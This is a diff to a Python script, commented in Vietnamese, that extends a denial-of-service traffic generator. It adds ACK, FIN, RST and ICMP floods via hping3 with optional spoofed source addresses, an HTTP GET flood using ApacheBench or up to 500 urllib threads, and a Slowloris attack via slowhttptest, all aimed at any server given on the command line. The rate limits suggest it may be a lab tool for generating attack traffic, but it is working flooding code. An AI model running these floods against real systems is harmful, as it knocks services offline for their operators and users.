@@ -68,13 +68,60 @@ def run_udp(server, mbps, duration, port):
     return subprocess.call(cmd)
 
 
+# ---- Mở rộng: thêm ACK/FIN/RST/ICMP (L3-4) và HTTP/Slow (L7) ----
+def run_hping(kind, server, duration, pps, port, spoof=False):
+    """ACK/FIN/RST flood (L4) và ICMP flood (L3) qua hping3, giới hạn rate."""
+    if shutil.which("hping3") is None:
+        print("Chưa cài hping3. Cài: sudo apt-get install hping3")
+        return 1
+    flag = {"ack": ["-A"], "fin": ["-F"], "rst": ["-R"], "icmp": ["--icmp"]}[kind]
+    interval_us = max(1, int(1_000_000 / max(1, pps)))
+    cmd = ["timeout", str(int(duration)), "hping3"] + flag
+    if kind != "icmp":
+        cmd += ["-p", str(port)]
+    cmd += ["-i", "u%d" % interval_us] + (["--rand-source"] if spoof else []) + [server]
+    print("[attack:%s] rate~%d pps, %ds ->" % (kind, pps, duration), " ".join(cmd))
+    return subprocess.call(cmd, stdout=subprocess.DEVNULL)
+
+
+def run_http(server, duration, conc, port):
+    """HTTP GET flood (L7). Ưu tiên ApacheBench (ab); thiếu thì dùng urllib."""
+    url = "http://%s:%d/" % (server, port)
+    if shutil.which("ab"):
+        cmd = ["timeout", str(int(duration) + 5), "ab", "-t", str(int(duration)),
+               "-c", str(conc), "-n", "100000000", url]
+        print("[attack:http] ab -c %d, %ds -> %s" % (conc, duration, url))
+        return subprocess.call(cmd, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    print("[attack:http] (ab chưa có) dùng urllib, %d luồng, %ds" % (conc, duration))
+    code = ("import time,threading,urllib.request\n"
+            "u=%r;end=time.time()+%d\n"
+            "def w():\n  while time.time()<end:\n    try:urllib.request.urlopen(u,timeout=2).read()\n    except Exception:pass\n"
+            "ts=[threading.Thread(target=w,daemon=True) for _ in range(min(%d,500))]\n"
+            "[t.start() for t in ts]\ntime.sleep(%d)\n" % (url, int(duration), conc, int(duration)))
+    return subprocess.call([sys.executable, "-c", code])
+
+
+def run_slow(server, duration, conc, port):
+    """Tấn công chậm (Slowloris) L7 — băng thông thấp, giữ kết nối dở dang."""
+    if shutil.which("slowhttptest") is None:
+        print("Chưa cài slowhttptest. Cài: sudo apt-get install slowhttptest")
+        return 1
+    cmd = ["timeout", str(int(duration) + 5), "slowhttptest", "-c", str(conc),
+           "-H", "-i", "10", "-r", "200", "-t", "GET",
+           "-u", "http://%s:%d/" % (server, port), "-l", str(int(duration))]
+    print("[attack:slow] slowhttptest -c %d, %ds" % (conc, duration))
+    return subprocess.call(cmd, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+
+
 def main():
     ap = argparse.ArgumentParser()
-    ap.add_argument("--type", choices=["syn", "udp"], required=True)
+    ap.add_argument("--type", choices=["syn", "ack", "fin", "rst", "udp", "icmp",
+                                       "http", "slow"], required=True)
     ap.add_argument("--server", required=True)
     ap.add_argument("--duration", type=float, required=True)
-    ap.add_argument("--pps", type=int, default=2000, help="syn: gói/giây (trần)")
+    ap.add_argument("--pps", type=int, default=2000, help="syn/ack/fin/rst/icmp: gói/giây (trần)")
     ap.add_argument("--mbps", type=int, default=8, help="udp: Mbps trần")
+    ap.add_argument("--conc", type=int, default=200, help="http/slow: số kết nối đồng thời")
     ap.add_argument("--port", type=int, default=80)
     ap.add_argument("--udp-tool", choices=["hping3", "iperf3"], default="hping3")
     ap.add_argument("--spoof", action="store_true",
@@ -87,7 +134,13 @@ def main():
 
     if args.type == "syn":
         sys.exit(run_syn(args.server, args.pps, args.duration, args.port, args.spoof))
-    else:
+    elif args.type in ("ack", "fin", "rst", "icmp"):
+        sys.exit(run_hping(args.type, args.server, args.duration, args.pps, args.port, args.spoof))
+    elif args.type == "http":
+        sys.exit(run_http(args.server, args.duration, args.conc, args.port))
+    elif args.type == "slow":
+        sys.exit(run_slow(args.server, args.duration, args.conc, args.port))
+    else:  # udp
         if args.udp_tool == "hping3":
             sys.exit(run_udp_hping(args.server, args.mbps, args.duration, args.port,
                                    spoof=args.spoof))
